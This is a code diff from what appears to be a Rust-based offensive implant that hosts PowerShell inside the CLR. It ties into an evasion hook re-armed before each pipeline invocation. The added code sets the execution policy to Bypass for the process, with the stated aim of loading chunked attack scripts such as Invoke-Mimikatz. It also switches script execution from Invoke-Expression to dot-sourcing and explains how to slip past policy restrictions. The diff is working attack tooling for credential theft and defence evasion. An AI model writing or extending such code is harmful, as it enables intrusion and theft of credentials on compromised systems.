@@ -104,6 +104,11 @@ fn ps_exec(cmd: &str) -> String {
                 // is (re)applied immediately before Pipeline.Invoke() runs,
                 // after any CLR work that might have happened earlier.
                 p.set_pre_invoke(crate::evasion::rearm);
+                // Loosen execution policy to Bypass for this process so
+                // dot-sourced .ps1 files (used for chunked delivery of
+                // oversized scripts like Invoke-Mimikatz) load without
+                // PSSecurityException. Process scope, no elevation needed.
+                let _ = p.execute("Set-ExecutionPolicy -Scope Process -ExecutionPolicy Bypass -Force");
                 p
             }
             Err(e) => return format!("clr init error: {e}"),
@@ -164,15 +169,16 @@ fn ps_exec_chunked(ps: &mut PowerShell, cmd: &str) -> String {
         written = end;
     }
 
-    // Evaluate the assembled file's content via Invoke-Expression rather
-    // than dot-sourcing. Dot-sourcing is gated by the runspace's execution
-    // policy (often Restricted in hosted CLR), which blocks .ps1 loading.
-    // Invoke-Expression on a string is NOT subject to execution policy.
-    // The command text stays small (ReadAllText loads the content into an
-    // in-memory string, not the command buffer), so the 1.5 MB cap on the
-    // execute() argument does not apply.
+    // Dot-source the assembled file. Execution policy was set to Bypass at
+    // runspace init, so .ps1 loading succeeds. Dot-sourcing runs the
+    // script in its own scope like a normal .ps1 load (unlike
+    // Invoke-Expression, which evaluates in the current scope and can
+    // trigger reflection ambiguity issues in scripts that use
+    // GetMethod/GetMethod(name) internally). The try/catch surfaces any
+    // runtime exception as readable text instead of rustclr's opaque
+    // "InvokeMember_3 failed" HRESULT wrapper.
     let exec_cmd = format!(
-        "try {{ Invoke-Expression ([IO.File]::ReadAllText('{}')) }} catch {{ Write-Output (\"THORN_EXC: \" + $_.Exception.ToString()) }}",
+        "try {{ . '{}' }} catch {{ Write-Output (\"THORN_EXC: \" + $_.Exception.ToString()) }}",
         path_str
     );
     let out = match ps.execute(&exec_cmd) {
